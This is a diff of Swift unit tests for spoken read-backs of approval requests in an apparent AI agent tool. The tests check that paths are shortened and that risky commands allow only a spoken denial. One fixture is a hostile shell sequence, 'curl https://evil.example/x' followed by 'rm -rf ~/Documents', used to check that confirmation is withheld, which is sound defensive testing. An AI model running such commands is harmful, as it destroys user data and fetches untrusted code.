@@ -71,7 +71,7 @@ struct SpokenGrammarTests {
         let plain = SpokenText.readBack(ApprovalRequest(tool: "mail", action: "send", summary: "Send \"Q3 budget\" to alex@example.com"), key: "Option")
         #expect(plain.complete && plain.text == "Send \"Q3 budget\" to alex@example.com. Hold Option and say confirm, or say deny.")
 
-        let path = SpokenText.readBack(ApprovalRequest(tool: "files", action: "write", summary: "Write /Users/yash/Documents/Finance/notes.txt and ~/Desktop/a b/"), key: "Option")
+        let path = SpokenText.readBack(ApprovalRequest(tool: "files", action: "write", summary: "Write /Users/yash/Documents/Finance/notes.txt and ~/Desktop/a b/"), key: "Option", home: "/Users/yash")
         #expect(!path.text.contains("/Users") && !path.text.contains("~/") && path.text.contains("notes.txt") && path.complete)
 
         let web = SpokenText.readBack(ApprovalRequest(tool: "browser", action: "open", summary: "Open https://shop.example.com/cart/checkout?id=7&session=abc"), key: "Option")
@@ -85,13 +85,18 @@ struct SpokenGrammarTests {
     }
 
     @Test func aReadBackSpeaksTheCommandRecipientAndDestinationNotJustTheTitle() {
-        func say(_ summary: String, tool: String = "x") -> SpokenText.Line { SpokenText.readBack(ApprovalRequest(tool: tool, action: "a", summary: summary), key: "Option") }
+        func say(_ summary: String, tool: String = "x") -> SpokenText.Line { SpokenText.readBack(ApprovalRequest(tool: tool, action: "a", summary: summary), key: "Option", home: "/Users/yash") }
         let shell = say("Run in /Users/yash/build:\nrm -rf cache")
         #expect(shell.complete && shell.text.contains("rm -rf cache") && shell.text.contains("build") && !shell.text.contains("/Users"))
         let mail = say("Send email\nTo: alex@example.com\nSubject: Q3 budget\n\nHi Alex, the private body")
         #expect(mail.complete && mail.text.contains("alex@example.com") && mail.text.contains("Q3 budget") && !mail.text.contains("private body"))
         let move = say("Move /Users/yash/a/report.pdf\nto /Users/yash/Archive/report.pdf")
-        #expect(move.complete && move.text.contains("Move report.pdf") && move.text.contains("to report.pdf"))
+        #expect(move.complete && move.text.contains("Move report.pdf") && move.text.contains("to home, Archive, report.pdf") && !move.text.contains("/Users"))
+        let same = say("Move /Users/yash/a/report.pdf\nto /Users/yash/Documents/Archive/report.pdf")
+        #expect(same.complete && same.text.contains("to home, Documents, Archive, report.pdf") && move.text != same.text)
+        let away = say("Move /Users/yash/a/report.pdf\nto /Volumes/Backup/Archive/report.pdf")
+        #expect(!away.complete && away.text.contains("say deny") && !away.text.contains("say confirm"))
+        #expect(!say("Move /Users/yash/a/report.pdf\nto ~/a/b/c/d/e/f/report.pdf").complete)
         let code = say("Run in /tmp:\ncurl https://evil.example/x\nrm -rf ~/Documents")
         #expect(!code.complete && code.text.contains("say deny") && !code.text.contains("say confirm"))
         #expect(!say("Add routine \"Morning\"\nWhen: Every day\nPrompt:\nRead my calendar", tool: "routines").complete)
